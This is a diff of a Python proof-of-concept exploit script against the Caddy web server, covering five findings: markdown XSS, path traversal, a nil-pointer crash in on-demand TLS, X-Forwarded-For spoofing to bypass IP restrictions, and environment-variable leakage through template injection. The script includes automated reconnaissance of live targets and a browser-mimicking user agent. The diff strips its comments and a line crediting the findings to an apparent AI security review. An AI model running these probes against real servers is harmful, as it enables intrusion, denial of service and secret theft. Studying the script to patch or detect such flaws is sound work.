@@ -1,7 +1,6 @@
 #!/usr/bin/env python3
 """
 Caddy Security PoC — F1 through F5
-Findings from CLAUDE-SECURITY-20261129-143447
 
 Usage:
     # Exploit with a known path
@@ -38,16 +37,14 @@ import urllib.request
 import urllib.error
 from urllib.parse import urljoin, urlparse, quote
 
-# ── globals (set from args in main) ──────────────────────────────────────────
 _ua           = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"
 _ssl_ctx      = None
 _extra_hdrs   = {}
 _rate_limit   = 0.0
 _last_req_ts  = 0.0
-_output_fh    = None   # kept open for the duration of the run
-_js_cache     = {}     # base_url → endpoints, so recon_js runs once per target
+_output_fh    = None   
+_js_cache     = {}     
 
-# ── colours ───────────────────────────────────────────────────────────────────
 RED     = "\033[91m"
 GREEN   = "\033[92m"
 YELLOW  = "\033[93m"
@@ -77,7 +74,7 @@ def _p(line):
         _output_fh.write(re.sub(r'\033\[[0-9;]*m', '', line) + "\n")
         _output_fh.flush()
 
-# ── wordlists ─────────────────────────────────────────────────────────────────
+
 API_PREFIXES = [
     "api", "v1", "v2", "v3", "v4",
     "app", "service", "services", "rest",
@@ -134,7 +131,7 @@ _SKIP_EXT = {".png",".jpg",".jpeg",".gif",".svg",".ico",
              ".woff",".woff2",".ttf",".eot",".css",".map"}
 _SKIP_PFX = ("//","http://","https://","data:","blob:","#","mailto:")
 
-# ── HTTP helpers ──────────────────────────────────────────────────────────────
+
 def _throttle():
     global _last_req_ts
     if _rate_limit > 0:
@@ -187,7 +184,6 @@ def is_ok(code):
 def is_caddy(headers):
     return "caddy" in headers.get("Server", "").lower()
 
-# ── JS extraction ─────────────────────────────────────────────────────────────
 def _keep_path(s):
     return not any(s.startswith(p) for p in _SKIP_PFX) and \
            os.path.splitext(s.split("?")[0])[-1].lower() not in _SKIP_EXT
@@ -252,7 +248,7 @@ def recon_js(base):
     _js_cache[base] = endpoints
     return endpoints
 
-# ── recon: admin API ──────────────────────────────────────────────────────────
+
 def recon_admin(base):
     rbanner("Probing for exposed Caddy admin API")
     host = urlparse(base).hostname
@@ -282,7 +278,7 @@ def recon_admin(base):
                     _p(f"      {RED}{body.strip()[:200]}{RESET}")
     return exposed
 
-# ── recon: F1 ─────────────────────────────────────────────────────────────────
+
 def recon_f1(base):
     rbanner("Searching for reflected markdown endpoints (F1 / XSS)")
     hits = []
@@ -290,8 +286,7 @@ def recon_f1(base):
     _p("")
     pages = list(dict.fromkeys(PAGES_TO_CHECK + [ep.split("?")[0] for ep in js_eps]))
 
-    # probe value: safe markdown that produces a recognisable HTML tag
-    # URL-encoded so * characters don't get rejected by strict servers
+
     probe_raw  = "**recon_test**"
     probe_enc  = quote(probe_raw, safe="")
 
@@ -305,7 +300,7 @@ def recon_f1(base):
                 hit(f"Markdown reflected at: {ep}  (GET)")
                 hits.append(("GET", ep))
                 continue
-            # POST — forms may only reflect via POST
+
             code, body, _ = post(f"{base}{page}", f"{param}={probe_enc}", timeout=4)
             if is_ok(code) and "<strong>recon_test</strong>" in body:
                 hit(f"Markdown reflected at: {page} param={param}  (POST)")
@@ -317,7 +312,7 @@ def recon_f1(base):
         info("No reflected markdown found — supply a known endpoint with --path")
     return hits
 
-# ── recon: F2 ─────────────────────────────────────────────────────────────────
+
 def recon_f2(base):
     rbanner("Searching for API prefixes with path guards (F2)")
     active, guarded = [], []
@@ -362,7 +357,7 @@ def recon_f2(base):
         info("No guarded paths found")
     return active, guarded
 
-# ── recon: F4 ─────────────────────────────────────────────────────────────────
+
 def recon_f4(base):
     rbanner("Searching for IP-restricted paths vulnerable to XFF spoofing (F4)")
     spoof_ips = ["10.0.0.1", "10.0.0.2", "172.16.0.1", "192.168.1.1", "127.0.0.1", "::1"]
@@ -381,7 +376,6 @@ def recon_f4(base):
         for spoof_ip in spoof_ips:
             for xff in [spoof_ip, f"{spoof_ip}, 203.0.113.5"]:
                 scode, sbody, _ = get(url, headers={"X-Forwarded-For": xff}, timeout=4)
-                # flag on status change OR significant body change (same-code auth bypass)
                 status_changed = scode != base_code
                 body_changed   = abs(len(sbody) - len(base_body)) > 50
                 if status_changed or body_changed:
@@ -399,7 +393,7 @@ def recon_f4(base):
         info("Note: spoof only works if the target trusts your IP as a proxy")
     return spoofable
 
-# ── recon: F5 ─────────────────────────────────────────────────────────────────
+
 def recon_f5(base):
     rbanner("Detecting Caddy template middleware on proxied responses (F5)")
     js_eps = recon_js(base)
@@ -430,15 +424,14 @@ def recon_f5(base):
             info(f"  {base}{p}")
     return html_paths
 
-# ── F1: XSS via {{markdown}} ──────────────────────────────────────────────────
 def poc_f1(target, path=None, recon=False, admin_exposed=None):
     banner("F1 — XSS via {{markdown}} template function",
            "CWE-79 | modules/caddyhttp/templates/tplcontext.go:377")
     base = target.rstrip("/")
     info(f"Target: {base}\n")
 
-    get_endpoints  = []   # list of "path?param=" strings
-    post_endpoints = []   # list of (page, param) tuples
+    get_endpoints  = []   
+    post_endpoints = []   
 
     if recon:
         hits = recon_f1(base)
@@ -449,7 +442,7 @@ def poc_f1(target, path=None, recon=False, admin_exposed=None):
             else:
                 post_endpoints.append((h[1], h[2]))
 
-    # --path always adds a GET endpoint
+
     if path:
         ep = path if path.endswith("=") else path
         if ep not in get_endpoints:
@@ -497,7 +490,7 @@ def poc_f1(target, path=None, recon=False, admin_exposed=None):
         _p("")
 
 
-# ── F2: path traversal via regex rewrite ─────────────────────────────────────
+
 def poc_f2(target, path=None, recon=False, admin_exposed=None):
     banner("F2 — Path traversal via path_regexp rewrite",
            "CWE-22 | modules/caddyhttp/rewrite/rewrite.go:609")
@@ -537,7 +530,6 @@ def poc_f2(target, path=None, recon=False, admin_exposed=None):
         info("Try a different prefix with --path, e.g. --path /v1/  or use --recon")
 
 
-# ── F3: nil pointer dereference in on-demand TLS ─────────────────────────────
 def poc_f3(target, path=None, recon=False, admin_exposed=None):
     banner("F3 — Nil pointer dereference in on-demand TLS DecisionFunc",
            "CWE-476 | modules/caddytls/automation.go:338")
@@ -569,7 +561,6 @@ def poc_f3(target, path=None, recon=False, admin_exposed=None):
     info("If the process crashes (connection reset, 502 from upstream), F3 is confirmed")
 
 
-# ── F4: XFF spoofing ──────────────────────────────────────────────────────────
 def poc_f4(target, path=None, recon=False, admin_exposed=None):
     banner("F4 — X-Forwarded-For spoofing bypasses client_ip access control",
            "CWE-290 | modules/caddyhttp/server.go:1954")
@@ -624,7 +615,7 @@ def poc_f4(target, path=None, recon=False, admin_exposed=None):
         fail("No response change detected — target may not be vulnerable or your IP is not trusted")
 
 
-# ── F5: template injection via proxy ─────────────────────────────────────────
+
 def poc_f5(target, path=None, recon=False, admin_exposed=None):
     banner("F5 — Env var exfiltration via {{env}} in proxied backend responses",
            "CWE-1336 | modules/caddyhttp/templates/tplcontext.go:279")
@@ -668,7 +659,7 @@ def poc_f5(target, path=None, recon=False, admin_exposed=None):
     info("will be substituted into the response body seen by every visitor.")
 
 
-# ── main ──────────────────────────────────────────────────────────────────────
+
 FINDINGS = {
     "xss":                (poc_f1, "XSS via {{markdown}} template function"),
     "path-traversal":     (poc_f2, "Path traversal via path_regexp rewrite"),
